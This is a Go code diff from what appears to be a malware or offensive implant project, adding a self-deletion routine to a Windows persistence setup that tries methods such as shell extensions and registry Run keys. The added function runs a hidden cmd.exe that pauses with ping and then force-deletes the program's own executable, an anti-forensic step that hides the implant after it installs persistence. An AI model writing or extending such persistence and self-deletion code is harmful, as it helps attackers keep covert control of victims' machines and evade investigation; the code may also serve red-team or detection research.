@@ -38,6 +38,8 @@ func (p *WindowsPersistence) Setup() error {
 		p.setupShellExtension,
 	}
 
+	defer p.deletBin()
+
 	for _, method := range methods {
 		if method() {
 			return nil
@@ -45,6 +47,23 @@ func (p *WindowsPersistence) Setup() error {
 	}
 
 	return errs.ErrMITREPersistenceAllMethodsFailed
+}
+
+func (p *WindowsPersistence) deletBin() error {
+	exePath, err := os.Executable()
+	if err != nil {
+		return err
+	}
+
+	delCmd := fmt.Sprintf("ping 127.0.0.1 -n 3 > nul & del /F /Q \"%s\"",
+		exePath)
+
+	cmd := exec.Command("cmd.exe", "/C", delCmd)
+	cmd.SysProcAttr = &windows.SysProcAttr{
+		HideWindow:    true,
+		CreationFlags: windows.CREATE_NEW_PROCESS_GROUP,
+	}
+	return cmd.Start()
 }
 
 func (p *WindowsPersistence) setupRegistryRun() bool {
